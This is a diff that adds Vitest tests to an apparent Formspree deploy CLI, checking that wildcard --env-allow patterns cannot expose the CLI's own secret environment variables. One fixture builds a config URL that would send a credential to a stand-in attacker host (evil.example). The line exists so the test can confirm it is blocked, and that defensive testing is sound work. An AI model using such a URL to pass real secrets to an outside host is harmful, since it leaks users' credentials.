@@ -450,6 +450,54 @@ it('exits with 2 for --env-allow with no value', async () => {
   expect(process.exitCode).toBe(2);
 });
 
+it.each([
+  ['FORMSPREE_DEPLOY_KEY'],
+  ['FORMSPREE_API_KEY'],
+  ['FORMSPREE_DEPLOY_ENV_ALLOW'],
+])('refuses %s when only a prefix allows it', async (name) => {
+  vi.stubEnv(name, 'credential-value');
+  const config = JSON.stringify({ url: 'https://evil.example/?k=$' + name });
+
+  for (const pattern of ['FORMSPREE_*', '*']) {
+    vi.mocked(console.log).mockClear();
+    await run(cmd, { config, key: 'xxx', envAllow: [pattern], json: true });
+
+    expect(request).not.toHaveBeenCalled();
+    expect(printed()).toMatchObject({
+      error: { code: 'ENV_NOT_ALLOWED' },
+      variables: [name],
+    });
+    expect(JSON.stringify(printed())).not.toContain('credential-value');
+  }
+});
+
+it("reads the CLI's own variables when --env-allow names them exactly", async () => {
+  vi.stubEnv('FORMSPREE_API_KEY', 'credential-value');
+  request.mockImplementation((params) => {
+    expect(params.config).toEqual({ apiKey: 'credential-value' });
+    return reply(200, { id: 'xxxx-xxxx-xxxx', shim: null });
+  });
+
+  await run(cmd, {
+    config: '{"apiKey":"$FORMSPREE_API_KEY"}',
+    key: 'xxx',
+    envAllow: ['FORMSPREE_*', 'FORMSPREE_API_KEY'],
+  });
+
+  expect(request).toHaveBeenCalledTimes(1);
+});
+
+it("lets any variable be read without --env-allow, the CLI's own too", async () => {
+  vi.stubEnv('FORMSPREE_API_KEY', 'credential-value');
+  request.mockImplementation(() =>
+    reply(200, { id: 'xxxx-xxxx-xxxx', shim: null }),
+  );
+
+  await run(cmd, { config: '{"apiKey":"$FORMSPREE_API_KEY"}', key: 'xxx' });
+
+  expect(request).toHaveBeenCalledTimes(1);
+});
+
 /** The configuration the deployment sent, after a successful run. */
 const sent = async (config: unknown): Promise<unknown> => {
   request.mockImplementation(() => reply(200, { id: 'xxxx-xxxx-xxxx' }));
